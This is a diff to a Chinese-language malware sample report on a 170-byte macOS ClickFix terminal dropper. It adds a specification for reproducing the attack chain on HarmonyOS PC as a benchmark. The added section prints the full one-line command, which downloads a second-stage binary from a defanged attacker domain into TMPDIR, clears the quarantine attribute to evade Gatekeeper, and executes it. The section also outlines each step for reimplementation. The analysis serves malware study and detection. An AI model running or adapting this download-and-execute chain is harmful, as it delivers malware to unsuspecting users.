@@ -25,6 +25,8 @@ analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: KEEP_VERIFIED
 audit_date: 2026-12-07
+behavior_5class: "ClickFix·终端粘贴命令诱导"
+harmony_demo_mapping: "ClickFix·终端粘贴命令诱导：ArkWeb 假验证页→复制单行 /bin/sh 命令→终端模拟器粘贴执行→cd ${TMPDIR:-/tmp} 下载 update、xattr 清隔离、chmod +x 直接运行。鸿蒙 PC 等效复现：未知可执行文件落到应用临时目录→去除来源标记（清除隔离/来源属性）→直接拉起执行，不在持久目录留痕。"
 ---
 # [sample] ClickFix_macOS_TmpUpdateDropper_58cb0b62（170字节macOS ClickFix终端单行下载器：落地TMPDIR清除隔离并直接执行）
 
@@ -87,3 +89,29 @@ audit_date: 2026-12-07
 - 二阶段 apps[.]bin 没有纳入取证范围；原 MD 通过 parent_event 联想出的 MacSync/AMOS 家族归属，在 ground_truth 里没有字节证据支撑。
 - 自动化标记 E8-MISSING-SOURCE-POOL：原 MD 缺少样本来源池与溯源字段，样本的信源可追溯性不完整。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`ClickFix·终端粘贴命令诱导`
+- **方案 A 归属赛道**：`ClickFix命令诱导`（细分类型：`clickfix_clipboard_lure`）
+- **对应鸿蒙 PC 模拟目标**：ClickFix·终端粘贴命令诱导：ArkWeb 假验证页→复制单行 /bin/sh 命令→终端模拟器粘贴执行→cd ${TMPDIR:-/tmp} 下载 update、xattr 清隔离、chmod +x 直接运行。鸿蒙 PC 等效复现：未知可执行文件落到应用临时目录→去除来源标记（清除隔离/来源属性）→直接拉起执行，不在持久目录留痕。
+- **界面诱骗规格（UI 复现要素）**：样本本体为 170 字节纯命令文本，不含任何 UI 素材；命令零伪装、无 echo 话术，诱骗界面完全在网页侧（本样本未采集）。[同族参考] 这类 ClickFix 假验证页通常显示「验证你是人类 / 修复下载错误」并配「复制命令」按钮，用户粘贴后命令即在终端静默执行，全程无二次确认。
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口): 用户在假验证页点击后，这条单行命令被写入剪贴板（ClickFix 标准入口；网页本体不在本样本内）。
+- Step 2 (身份伪装/绕过): 命令以 /bin/sh -c 包裹、无任何提示文本，粘贴进终端即执行，不触发任何 GUI 授权对话。
+- Step 3 (诱骗界面与交互): cd "${TMPDIR:-/tmp}" 切入易失临时目录，再用 curl -fsSL 从 hxxps://54654[.]alphacinder[.]digital/apps[.]bin 下载 update，静默无输出。
+- Step 4 (关键系统API/命令调用): xattr -c update 2>/dev/null || true 抹除 quarantine 扩展属性，规避 Gatekeeper 隔离位；chmod +x update && ./update 无签名/哈希校验直接执行。
+- Step 5 (窃密/持久化/外传): 二阶段 apps[.]bin 载荷未获取（样本仅 170 字节）；[同族参考] 按 ClickFix→MacSync/AMOS 系链路补全下游假密码弹窗、钥匙串/浏览器凭据窃取与持久化。
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- 全 170 字节命令实测：/bin/sh -c 'cd "${TMPDIR:-/tmp}" && curl -fsSL hxxps://54654[.]alphacinder[.]digital/apps[.]bin -o update && xattr -c update 2>/dev/null || true && chmod +x update && ./update'
+- xattr -c update 抹除 quarantine 隔离扩展属性（规避 Gatekeeper 首启拦截）
+- chmod +x update && ./update：下载后无签名/哈希校验即执行，属典型最小二段式 dropper
+- 落地路径 ${TMPDIR:-/tmp} 为易失临时目录，不写 LaunchAgent/不落持久路径（攻击面 metadata：tmpdir_staging、unsigned_binary_fetch）
+
+> **静态 vs 动态边界诚实声明**：170 字节命令本体（defanged 下载域名、xattr -c、chmod +x、./update）为全字节静态实证；apps[.]bin 二阶段载荷未获取、无法解包分析，其后行为按 ClickFix 同族动态参考标注。
+<!-- HARMONYOS_REPRO_END -->
